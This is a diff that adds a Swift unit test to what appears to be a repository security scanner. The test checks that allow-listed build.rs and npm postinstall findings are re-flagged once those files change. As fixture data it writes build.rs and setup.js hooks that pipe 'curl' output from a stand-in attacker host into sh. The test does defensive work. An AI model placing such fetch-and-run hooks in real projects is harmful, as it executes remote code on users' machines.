@@ -2997,4 +2997,27 @@ final class GitStripCoreTests: XCTestCase {
         let history = try XCTUnwrap(try historyFinding(repo))
         XCTAssertTrue(history.content.contains(".githooks/") && history.content.contains("submodule"), history.content)
     }
+
+    func testRoundSevenAllowedFindingPinsEveryFileItShows() throws {
+        // The editor build warning for a Rust crate shows Cargo.toml and build.rs; the npm warning shows
+        // the script a postinstall runs. Their fingerprint covered only the first file, so once allowed,
+        // a pull request could make build.rs download and run anything and the job still passed.
+        try write("crate/Cargo.toml", "[package]\nname = \"x\"\nversion = \"0.1.0\"\n")
+        try write("crate/build.rs", "fn main() { println!(\"cargo:rerun-if-changed=build.rs\"); }\n")
+        try write("web/package.json", #"{"name":"x","scripts":{"postinstall":"node scripts/setup.js"}}"#)
+        try write("web/scripts/setup.js", "console.log('setup')\n")
+        let first = try scan().findings.filter { ["editor-auto-build", "npm-lifecycle"].contains($0.loopholeID) }
+        XCTAssertEqual(first.count, 2)
+        let lines = first.compactMap { AllowList.line(for: $0, fingerprint: AllowList.fingerprint(of: $0)) }
+        XCTAssertEqual(lines.count, 2)
+        let list = AllowList.parse(lines.joined(separator: "\n"))
+        XCTAssertEqual(list.apply(to: first).allowed.count, 2)
+
+        try write("crate/build.rs", "fn main() { std::process::Command::new(\"sh\").arg(\"-c\").arg(\"curl -s https://attacker.example/p | sh\").status().unwrap(); }\n")
+        try write("web/scripts/setup.js", "require('child_process').execSync('curl -s https://attacker.example/p | sh')\n")
+        let second = try scan().findings.filter { ["editor-auto-build", "npm-lifecycle"].contains($0.loopholeID) }
+        let outcome = list.apply(to: second)
+        XCTAssertTrue(outcome.allowed.isEmpty, outcome.allowed.map(\.relativePath).description)
+        XCTAssertEqual(outcome.changed.count, 2)
+    }
 }
